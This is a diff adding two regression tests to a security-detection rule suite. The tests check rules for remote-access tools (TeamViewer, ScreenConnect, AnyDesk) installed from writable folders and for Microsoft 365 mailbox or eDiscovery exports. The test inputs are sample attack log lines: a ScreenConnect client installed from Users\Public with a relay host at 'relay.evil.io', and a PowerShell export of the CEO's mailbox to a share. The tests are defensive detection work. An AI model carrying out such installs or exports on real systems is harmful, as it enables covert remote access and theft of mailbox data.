@@ -20736,6 +20736,126 @@ function goCaseWords(src: string, probe: string): string[] {
     "883: the Workspace rule's rename is declared in RETIRED_RULE_NAMES, so an existing row is carried across rather than orphaned");
 }
 
+
+// ── 884. A word boundary the vendor's own filename breaks ──────────────────
+//
+// `Remote-Access Tool Deployed From an Unusual Location` names TeamViewer and
+// matched `\bteamviewer\b`. The file a TeamViewer deployment actually writes is
+// `TeamViewer_Setup.exe`, and that boundary CANNOT match it: the next character
+// is `_`, which is a word character. The rule named the tool and could not see
+// the tool arriving. `Splashtop_Streamer_Windows.exe` failed the same way.
+//
+// The leading boundary is the one that matters — it is what stops a token
+// firing inside an unrelated word, which is what rules:collide checks. The
+// trailing one was doing nothing but excluding the real filenames.
+//
+// Second defect in the same rule: `\Users\Public\` was absent from the
+// user-writable-path list. It is the drop directory an intruder reaches for
+// first — world-writable, no per-user path to guess, survives a switch of
+// account — and a ScreenConnect client installed from there with its relay host
+// in `/e=` matched neither condition.
+{
+  const src884 = read("server/rules/pack14-batch-88-vpn-and-remote-access-threats.ts")
+    .replace(/^[ \t]*\/\/[^\n]*$/gm, "");
+  const at = src884.indexOf('name: "Remote-Access Tool Deployed From an Unusual Location"');
+  ok(at >= 0, "884: the remote-access-tool rule is still in the library");
+  const blk = src884.slice(at, src884.indexOf("ruleLogic", at));
+  const pos: RegExp[] = [];
+  for (const m of blk.matchAll(/operator: "regex", value: "((?:[^"\\]|\\.)*)"/g)) {
+    const cleaned = (JSON.parse('"' + m[1] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
+    ok(cleaned.length <= 500, `884: the remote-access rule stays inside the 500-char shape cap  [${cleaned.length}]`);
+    pos.push(new RegExp(cleaned, "i"));
+  }
+  ok(pos.length === 2, "884: the tool name and the arrival path are separate conditions — either alone is not evidence");
+  const [tool, arrival] = pos;
+  const fires = (line: string) => pos.every((r) => r.test(line));
+
+  // The names, as the vendors ship them.
+  for (const [file, want] of [
+    ["TeamViewer_Setup.exe", true], ["TeamViewer_Host_Setup.exe", true],
+    ["Splashtop_Streamer_Windows.exe", true], ["ScreenConnect.ClientSetup.exe", true],
+    ["AnyDeskMSI.exe", true], ["AnyDesk.exe", true],
+  ] as Array<[string, boolean]>) {
+    ok(tool.test(file) === want,
+      `884: the tool condition reads the installer's own filename \`${file}\` — the trailing \\b used to exclude exactly these`);
+  }
+  // …and still does not fire inside an unrelated word, which is the leading
+  // boundary's job and what rules:collide exists to check.
+  for (const notATool of ["myteamviewerclone.exe", "xanydesk.dll", "notsplashtop.exe"]) {
+    ok(!tool.test(notATool),
+      `884: …while \`${notATool}\` is not a match, because the LEADING boundary is intact`);
+  }
+
+  for (const [path, want, why] of [
+    ["C:\\Users\\Public\\x.exe", true, "Users\\Public — world-writable, and it was missing"],
+    ["C:\\Windows\\Temp\\x.exe", true, "Windows\\Temp"],
+    ["C:\\PerfLogs\\x.exe", true, "PerfLogs"],
+    ["C:\\Program Files\\AnyDesk\\AnyDesk.exe --service", false,
+      "an install directory — this is the licensed deployment the rule exists to ignore"],
+    ["C:\\ProgramData\\AnyDesk\\AnyDesk.exe", false,
+      "ProgramData, deliberately NOT on the list because AnyDesk installs itself there"],
+  ] as Array<[string, boolean, string]>) {
+    ok(arrival.test(path) === want, `884: the arrival condition ${want ? "reads" : "ignores"} ${why}`);
+  }
+
+  // End to end, on the lines that were measured silent.
+  const sysmon = (image: string, cmd: string) =>
+    `Process Create: Image: ${image} CommandLine: ${cmd} User: CORP\\jdoe`;
+  ok(fires(sysmon("C:\\Windows\\Temp\\TeamViewer_Setup.exe", "TeamViewer_Setup.exe /S /norestart APITOKEN=xyz")),
+    "884: a silent RMM install from Windows\\Temp fires — it did not before, on either condition");
+  ok(fires(sysmon("C:\\Users\\Public\\ScreenConnect.ClientSetup.exe", "ScreenConnect.ClientSetup.exe /s /e=Access&h=relay.evil.io")),
+    "884: …as does a client installed from Users\\Public with its relay host in /e=");
+  ok(!fires(sysmon("C:\\Program Files (x86)\\TeamViewer\\TeamViewer.exe", "\"C:\\Program Files (x86)\\TeamViewer\\TeamViewer.exe\"")),
+    "884: …and a licensed TeamViewer from Program Files stays quiet");
+  ok(!fires(sysmon("C:\\Windows\\System32\\robocopy.exe", "robocopy C:\\data D:\\backup /s /e")),
+    "884: …and a backup job using /s and /e stays quiet, because condition one requires a remote-access tool");
+
+  // MY OWN FALSE POSITIVE, pinned. Adding `/s` as a silent-install flag made
+  // this rule fire on a nightly rclone backup within the same edit: rclone's
+  // progress line reads `21.4 MiB/s,` and a bare `/s\\b` matches the throughput
+  // unit. rclone is on the tool list, so both conditions were satisfied by a
+  // backup doing its job. The false-positive bench caught it; the flag is
+  // anchored to a preceding space now, and this is the line that proves it.
+  ok(!fires("rclone[3]: Transferred: 4.211 GiB / 4.211 GiB, 100%, 21.4 MiB/s, ETA 0s (corp-backups:nightly/3)"),
+    "884: a throughput unit is not an install flag — `MiB/s` must not read as `/s`");
+}
+
+// ── 885. The cmdlet, not the audit record ──────────────────────────────────
+//
+// `Mailbox Exported to PST or eDiscovery Export` named the PowerShell that
+// creates an export action — `New-ComplianceSearchAction … Export` — and the
+// phrase "eDiscovery export mailbox". Microsoft 365's unified audit log writes
+// neither. What it writes when an export runs is `SearchExported`, and
+// `SearchExportDownloaded` when somebody collects the result. So the PORTAL
+// route — the one an attacker with a compliance role uses, and the one that
+// needs no PowerShell at all — was silent.
+{
+  const src885 = read("server/rules/pack01-gaps-found-by-sweeping-the-library-for-security.ts")
+    .replace(/^[ \t]*\/\/[^\n]*$/gm, "");
+  const at = src885.indexOf('name: "Mailbox Exported to PST or eDiscovery Export"');
+  ok(at >= 0, "885: the mailbox-export rule is still in the library");
+  const blk = src885.slice(at, src885.indexOf("ruleLogic", at));
+  const m = /operator: "regex", value: "((?:[^"\\]|\\.)*)"/.exec(blk);
+  ok(m !== null, "885: …and still carries an export-operation regex");
+  const cleaned = (JSON.parse('"' + (m?.[1] ?? "") + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
+  ok(cleaned.length <= 500, `885: the export pattern stays inside the 500-char shape cap  [${cleaned.length}]`);
+  const re = new RegExp(cleaned, "i");
+  for (const [line, want, why] of [
+    ["SearchExported by attacker@corp.com", true, "an eDiscovery export run from the portal"],
+    ["SearchExportDownloaded by attacker@corp.com", true, "…and the export being collected"],
+    ["New-ComplianceSearch by a@corp.com ExchangeLocation=All", true,
+      "a search pointed at EVERY mailbox in the tenant — the collection step whatever the intent"],
+    ["New-MailboxExportRequest -Mailbox ceo -FilePath \\\\fs\\x.pst", true,
+      "the PowerShell route the rule already read, which must keep working"],
+    ["New-ComplianceSearch by legal@corp.com ExchangeLocation=jdoe@corp.com", false,
+      "a search scoped to ONE mailbox — ordinary legal-hold work"],
+    ["SearchStarted by legal@corp.com", false,
+      "a search being RUN, which collects nothing off the tenant"],
+  ] as Array<[string, boolean, string]>) {
+    ok(re.test(line) === want, `885: the export rule ${want ? "reads" : "ignores"} ${why}`);
+  }
+}
+
 console.log("\n═══════════════════════════════════════════════════");
 console.log(`  Security regression gate: ${passed} passed, ${failed} failed`);
 console.log("═══════════════════════════════════════════════════");
